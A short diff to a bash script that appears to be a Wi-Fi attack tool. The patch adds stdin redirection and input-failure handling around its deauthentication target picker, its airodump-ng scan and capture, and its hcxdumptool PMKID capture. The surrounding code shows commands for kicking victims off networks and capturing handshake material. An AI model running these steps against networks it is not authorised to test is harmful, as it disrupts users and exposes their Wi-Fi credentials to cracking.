@@ -346,7 +346,8 @@ pick_deauth_target() {
   printf '    %s2%s) One device     %s(pick a single connected victim)%s\n\n' "$BOLD" "$RESET" "$GREY" "$RESET"
   local w
   while true; do
-    printf '  %sChoose 1 or 2:%s ' "$BOLD" "$RESET"; read -r w
+    printf '  %sChoose 1 or 2:%s ' "$BOLD" "$RESET"
+    read -r w || { echo; warn "No input available — defaulting to blanket."; TARGET_CLIENT=""; return; }
     [[ "$w" == 1 || "$w" == 2 ]] && break
     warn "1 or 2. Pick your level of rudeness."
   done
@@ -651,7 +652,7 @@ scan_phase() {
   SCAN_STOP=0
   rm -f "${SCAN_PREFIX}"-*.csv 2>/dev/null
   airodump-ng --band abg --write-interval 1 --output-format csv \
-              -w "$SCAN_PREFIX" "$MON" >/dev/null 2>&1 &
+              -w "$SCAN_PREFIX" "$MON" </dev/null >/dev/null 2>&1 &
   SCAN_PID=$!
   local START; START=$(date +%s)
   trap 'SCAN_STOP=1' INT
@@ -812,7 +813,7 @@ start_capture() {
   printf '%s      airodump-ng -c %s --bssid %s -w <cap> (pcap+csv)%s\n' "$DIM" "$T_CH" "$T_BSSID" "$RESET"
   rm -f "${CAP_PREFIX}"-*.cap "${CAP_PREFIX}"-*.csv 2>/dev/null
   airodump-ng -c "$T_CH" --bssid "$T_BSSID" -w "$CAP_PREFIX" \
-              --output-format pcap,csv "$MON" >/dev/null 2>&1 &
+              --output-format pcap,csv "$MON" </dev/null >/dev/null 2>&1 &
   CAP_PID=$!
   CAPFILE="${CAP_PREFIX}-01.cap"
 }
@@ -977,7 +978,7 @@ do_pmkid() {
 
   info "Launching hcxdumptool on channel $T_CH ${GREY}(it takes over the card)${RESET}"
   printf '%s      hcxdumptool -i %s -c %sa --bpf=<target> -w pmkid.pcapng%s\n' "$DIM" "$MON" "$T_CH" "$RESET"
-  hcxdumptool -i "$MON" -c "${T_CH}a" --bpf="$bpf" -w "$pcap" --rds=0 >"$hlog" 2>&1 &
+  hcxdumptool -i "$MON" -c "${T_CH}a" --bpf="$bpf" -w "$pcap" --rds=0 </dev/null >"$hlog" 2>&1 &
   CAP_PID=$!
   sleep 3
 
